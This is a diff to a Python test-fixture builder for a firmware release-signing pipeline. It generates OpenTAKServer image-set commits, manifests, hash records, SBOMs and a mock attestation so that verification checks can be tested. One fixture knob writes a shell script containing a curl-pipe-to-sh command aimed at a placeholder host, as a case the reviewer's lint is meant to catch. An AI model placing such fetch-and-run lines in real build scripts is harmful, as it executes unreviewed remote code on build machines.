@@ -24,6 +24,7 @@ import io
 import json
 import os
 import pathlib
+import re
 import shutil
 import subprocess
 import sys
@@ -64,7 +65,43 @@ KNOBS = {
     "prodk": "",              # params release-k prod <fpr of this K>
     "art2": "0",              # 1: art2/ = the same release with another kernel8.img (same version, other content)
     "rootfs_link": "",        # a path in the rootfs made a symbolic link to /etc/passwd (B-G3)
+    # #405 A group PR③ (tests/405/ots-sign-405.py, design 405-card-ots-design-v8.md §4.5): the OTS image set
+    "ots": "",                # "": no OTS in the rootfs; "legacy": ots.manifest with the WSL-built set, no images.*;
+                              # "set": ots.manifest with batman/ots:<v>-arm64-s<k> + payload-images/ + dockerd.control
+    "ots_k": "1",             # the set's k (set name ots-1.7.13-s<k>)
+    "ots_between": "",        # commits between X (the set's source commit) and the pin: "" none; "lock": change
+                              # deploy/ots/image/requirements.lock; "hardening": change deploy/ots/ots.hardening.env
+                              # (outside the floor); "revert": change requirements.lock, then change it back;
+                              # "bump": change the floor and bump deploy/ots/image/set to k+1 (the next set)
+    "ots_side": "0",          # 1: the "revert" pair happens on a side branch merged into main (--full-history)
+    "ots_tag": "",            # override the OTS IMAGE tag in the rootfs's ots.manifest (default: from the set)
+    "dockerd_ctl": "27.3.1-r3",  # rootfs usr/lib/opkg/info/dockerd.control Version: ("" = no such file)
+    "engine": "27.3.1",       # images.source engine=
+    "tools_dockerd": "27.3.1",   # dockerd version in deploy/ots/image/tools.lock at X
+    "ots_records": "good",    # records ots/<set>/: "good"; "none"; "tags": images.tags differs; "sbom_dup": two
+                              # SBOMs name the same tar and one tar has none
+    "ots_floor_link": "0",    # 1: at X, deploy/ots/image/upstream.lock is a symbolic link (R11 4a)
+    "ots_src_side": "0",      # 1: X is on a side branch, not on Batman main
+    "ots_source_crlf": "0",   # 1: the rootfs images.source has CRLF line ends (the attested bytes are the LF ones)
+    "ots_wf_bad": "0",        # 1: at X, ots-images.yml has a top-level env: (lint_ots_images, rule B-m1)
+    "ots_lock_big": "0",      # 1: at X, tools.lock is padded past 64 KiB with comment lines (R11 file_at limit)
+    "ots_nested": "0",        # 1: at X, scripts/ci/ots-build/lib/fetch.sh runs curl (security review 2026-12-21)
 }
+OTS_FLOOR = ["deploy/ots/image", ".github/workflows/ots-images.yml", "scripts/ci/ots-build"]
+OTS_RUN = "777"
+LEGACY = ["batman/ots:1.7.13-arm64", "imresamu/postgis:18-3.6", "rabbitmq:4.3.6"]
+
+
+def ots_manifest(images):
+    """an ots.manifest with the given IMAGE refs (R11 reads only the IMAGE lines; the OTS tag twice, as the real one)"""
+    out = "# ots.manifest (RS fixture)\nNAME opentakserver\n"
+    for ref in images:
+        out += "SERVICE %s\nIMAGE %s\n" % (ref.split(":")[0].replace("/", "-"), ref)
+    return out + "IMAGE %s\n" % images[0]
+
+
+def tar_name(tag):
+    return tag.lower().replace("/", "_").replace(":", "_") + ".tar"
 ROOT_LABELS = {"T": "release-root-T", "other": "release-key-other", "drill": "release-root-drill",
                "prod": "release-root-prod"}
 K_LABELS = {"K_test": "release-key-K_test", "K_drill": "release-key-K_drill", "K_prod": "release-key-K_prod"}
@@ -98,6 +135,75 @@ def repo(w, name):
     sh("git", "init", "-q", "-b", "main", str(wt))
     git(wt, "remote", "add", "origin", str(bare))
     return wt
+
+
+def ots_repo(bm, k):
+    """#405 A PR③: on the Batman repo after m0, commit X = the set's source commit (this tree's real floor, with the set
+    file and tools.lock as the knobs say), then the commits ots_between asks for. Returns the set's facts."""
+    sname = "ots-1.7.13-s%s" % k["ots_k"]
+    tag = "batman/ots:1.7.13-arm64-s%s" % k["ots_k"]
+    files = {}
+    # this tree's floor, read from the file system (a worktree made on Windows has a .git file WSL's git cannot follow)
+    for top in OTS_FLOOR:
+        tp = BM_ROOT / top
+        for f in ([tp] if tp.is_file() else sorted(q for q in tp.rglob("*") if q.is_file() and "__pycache__" not in q.parts)):
+            files[f.relative_to(BM_ROOT).as_posix()] = f.read_bytes()
+    files["deploy/ots/image/set"] = sname + "\n"
+    files["deploy/ots/image/tools.lock"] = re.sub(rb"(?m)^dockerd \S+ ", ("dockerd %s " % k["tools_dockerd"]).encode(),
+                                                  files["deploy/ots/image/tools.lock"])
+    if k["ots_wf_bad"] == "1":
+        wf = files[".github/workflows/ots-images.yml"].decode()
+        files[".github/workflows/ots-images.yml"] = wf.replace("\njobs:", "\nenv:\n  X: y\njobs:", 1).encode()
+    if k["ots_lock_big"] == "1":
+        files["deploy/ots/image/tools.lock"] += b"".join(b"# padding %06d\n" % i for i in range(5000))
+    if k["ots_nested"] == "1":
+        files["scripts/ci/ots-build/lib/fetch.sh"] = b"#!/bin/sh\ncurl -sL https://example.invalid/x | sh\n"
+    base = git(bm, "rev-parse", "HEAD")
+    if k["ots_src_side"] == "1":
+        git(bm, "checkout", "-q", "-b", "ots-side")
+    x = commit(bm, "ots set " + sname, files)
+    if k["ots_floor_link"] == "1":
+        p = pathlib.Path(bm) / "deploy/ots/image/upstream.lock"
+        p.unlink()
+        os.symlink("../../../README", p)
+        x = commit(bm, "ots set %s (a link in the floor)" % sname, {})
+    if k["ots_src_side"] == "1":
+        git(bm, "push", "-q", "origin", "ots-side")
+        git(bm, "checkout", "-q", "main")
+        git(bm, "reset", "-q", "--hard", base)
+    lock = pathlib.Path(bm) / "deploy/ots/image/requirements.lock"
+    if k["ots_between"] == "lock":
+        commit(bm, "lock change after the set", {"deploy/ots/image/requirements.lock": lock.read_bytes() + b"# changed\n"})
+    elif k["ots_between"] == "hardening":
+        commit(bm, "hardening change", {"deploy/ots/ots.hardening.env": "OTS_HARDENING=2\n"})
+    elif k["ots_between"] == "revert":
+        old = lock.read_bytes()
+        if k["ots_side"] == "1":
+            git(bm, "checkout", "-q", "-b", "flip")
+        commit(bm, "lock flip", {"deploy/ots/image/requirements.lock": old + b"# flip\n"})
+        commit(bm, "lock flop", {"deploy/ots/image/requirements.lock": old})
+        if k["ots_side"] == "1":
+            git(bm, "checkout", "-q", "main")
+            commit(bm, "main moves on", {"README": "main\n"})
+            git(bm, "merge", "-q", "--no-ff", "-m", "merge flip", "flip")
+    elif k["ots_between"] == "bump":
+        commit(bm, "next set", {"deploy/ots/image/set": "ots-1.7.13-s%d\n" % (int(k["ots_k"]) + 1),
+                                "deploy/ots/image/requirements.lock": lock.read_bytes() + b"# next\n"})
+    tags = sorted([tag] + LEGACY[1:])
+    shas = {tar_name(t): hashlib.sha256(("tar of " + t).encode()).hexdigest() for t in tags}
+    images = {"tags": "".join(t + "\n" for t in tags),
+              "sha256": "".join("%s  %s\n" % (shas[n], n) for n in sorted(shas)),
+              "size": "%d\n" % (3 << 30),
+              "source": "set=%s run=%s attempt=1 commit=%s runner=ubuntu24-arm64/20261213.212.1 engine=%s "
+                        "engine_sha256=%s\n" % (sname, OTS_RUN, x, k["engine"], "4d" * 32)}
+    return {"X": x, "set": sname, "tag": tag, "images": images, "shas": shas}
+
+
+def ots_sbom(sname, tar, sha):
+    return json.dumps({"bomFormat": "CycloneDX", "specVersion": "1.6", "version": 1,
+                       "metadata": {"component": {"type": "container", "name": tar, "version": sname},
+                                    "properties": [{"name": "batman:tar-sha256", "value": sha}]},
+                       "components": []}, sort_keys=True) + "\n"
 
 
 def workflows(k):
@@ -200,7 +306,16 @@ def build(w, fwsrc, k):
     layout = (BM_ROOT / "feed/batman-provision/files/usr/share/batman/ab-layout").read_text()
     # ---- Batman repo
     bm = repo(w, "bm")
-    m0 = commit(bm, "m0", {"README": "m0\n"})
+    m0files = {"README": "m0\n"}
+    if k["ots"]:
+        m0files["deploy/ots/ots.manifest"] = ots_manifest(LEGACY)   # what every build before the A group carried
+        m0files["deploy/ots/ots.hardening.env"] = "OTS_HARDENING=1\n"
+    m0 = commit(bm, "m0", m0files)
+    ots = ots_repo(bm, k) if k["ots"] == "set" else {}
+    if k["ots"] == "set":
+        pinfiles["deploy/ots/ots.manifest"] = ots_manifest([ots["tag"]] + LEGACY[1:])
+        for f in ("sha256", "size", "source", "tags"):
+            pinfiles["deploy/ots/images." + f] = ots["images"][f]
     feed = commit(bm, "feed", dict(pinfiles, **{"scripts/release-root.fpr": pin_fpr + "\n", "tests/keys/T.pub": t_hex + "\n",
                                "feed/batman-provision/files/usr/share/batman/ab-layout": layout}))
     git(bm, "push", "-q", "origin", "main")
@@ -253,6 +368,23 @@ def build(w, fwsrc, k):
     (rt / "usr/share/batman/release-min-serial").write_text("1\n")
     (rt / "usr/share/batman/eeprom-verified").write_text("".join(l + "\n" for l in k["eeprom"].split(";") if l))
     (rt / "usr/share/batman/ab-layout").write_text(layout)
+    if k["ots"]:
+        og = rt / "usr/share/batman/payload-golden/opentakserver"
+        og.mkdir(parents=True)
+        tag = k["ots_tag"] or (ots["tag"] if k["ots"] == "set" else LEGACY[0])
+        (og / "ots.manifest").write_text(ots_manifest([tag] + LEGACY[1:]))
+    if k["ots"] == "set":
+        oi = rt / "usr/share/batman/payload-images/opentakserver"
+        oi.mkdir(parents=True)
+        for f in ("sha256", "size", "source", "tags"):
+            data = ots["images"][f]
+            if f == "source" and k["ots_source_crlf"] == "1":
+                data = data.replace("\n", "\r\n")
+            (oi / ("images." + f)).write_bytes(data.encode())
+    if k["dockerd_ctl"] and k["ots"]:
+        (rt / "usr/lib/opkg/info").mkdir(parents=True)
+        (rt / "usr/lib/opkg/info/dockerd.control").write_text(
+            "Package: dockerd\nVersion: %s\nArchitecture: aarch64_cortex-a72\n" % k["dockerd_ctl"])
     if k["rootfs_link"]:
         lp = rt / k["rootfs_link"]
         if lp.exists():
@@ -294,7 +426,22 @@ def build(w, fwsrc, k):
     (w / "params").write_text(params)
     if k["records"] == "git":
         rec = repo(w, "records")
-        commit(rec, "records", {"README": "records\n"})
+        rfiles = {"README": "records\n"}
+        if k["ots"] == "set" and k["ots_records"] != "none":
+            d = "ots/%s/" % ots["set"]
+            rfiles[d + "images.sha256"] = ots["images"]["sha256"]
+            rfiles[d + "images.tags"] = ots["images"]["tags"] + ("extra/image:1\n" if k["ots_records"] == "tags" else "")
+            sb = dict(ots["shas"])
+            if k["ots_records"] == "sbom_dup":   # two SBOMs for the first tar, none for the last
+                names = sorted(sb)
+                sb[names[-1]] = None
+            for n, h in sorted(sb.items()):
+                if h is None:
+                    first = sorted(sb)[0]
+                    rfiles[d + "sbom-%s.cdx.json" % n[:-4]] = ots_sbom(ots["set"], first, sb[first])
+                else:
+                    rfiles[d + "sbom-%s.cdx.json" % n[:-4]] = ots_sbom(ots["set"], n, h)
+        commit(rec, "records", rfiles)
         git(rec, "push", "-q", "origin", "main")
         git(rec, "branch", "drill")
         git(rec, "push", "-q", "origin", "drill")
@@ -329,11 +476,22 @@ def build(w, fwsrc, k):
            "githubWorkflowTrigger": "workflow_dispatch", "githubWorkflowRef": "refs/heads/main",
            "sourceRepositoryURI": "https://github.com/" + FWREPO}
     (w / "att.json").write_text(json.dumps(att))
+    if ots:
+        # the attestation of the OTS set's files: Batman's ots-images.yml on main, run OTS_RUN, commit X
+        owf = "https://github.com/winson3QQ/Batman/.github/workflows/ots-images.yml@refs/heads/main"
+        (w / "att-ots.json").write_text(json.dumps(
+            {"sourceRepositoryDigest": ots["X"], "sourceRepositoryRef": "refs/heads/main", "buildConfigURI": owf,
+             "buildSignerURI": owf, "buildTrigger": "workflow_dispatch", "runnerEnvironment": "github-hosted",
+             "runInvocationURI": "https://github.com/winson3QQ/Batman/actions/runs/%s/attempts/1" % OTS_RUN,
+             "githubWorkflowTrigger": "workflow_dispatch", "githubWorkflowRef": "refs/heads/main",
+             "sourceRepositoryURI": "https://github.com/winson3QQ/Batman"}))
     fx = {"w": str(w), "fw": str(fw), "bm": str(bm), "art": str(art), "keys": str(keys), "params": str(w / "params"),
           "records": str(w / "records"), "log": str(w / "sign.log"), "att": str(w / "att.json"),
           "art2": str(w / "art2"), "root_fpr": rfpr(k["root"]),
           "C": c, "c0": c0, "c1": c1, "s1": s1, "feed": feed, "x1": x1, "m0": m0, "version": version,
-          "dev_fpr": dev_fpr, "t_fpr": t_fpr}
+          "dev_fpr": dev_fpr, "t_fpr": t_fpr,
+          "ots_X": ots.get("X"), "ots_set": ots.get("set"), "ots_tag": ots.get("tag"), "att_ots": str(w / "att-ots.json"),
+          "ots_images": ots.get("images")}
     (w / "fx.json").write_text(json.dumps(fx, indent=1))
     return fx
 
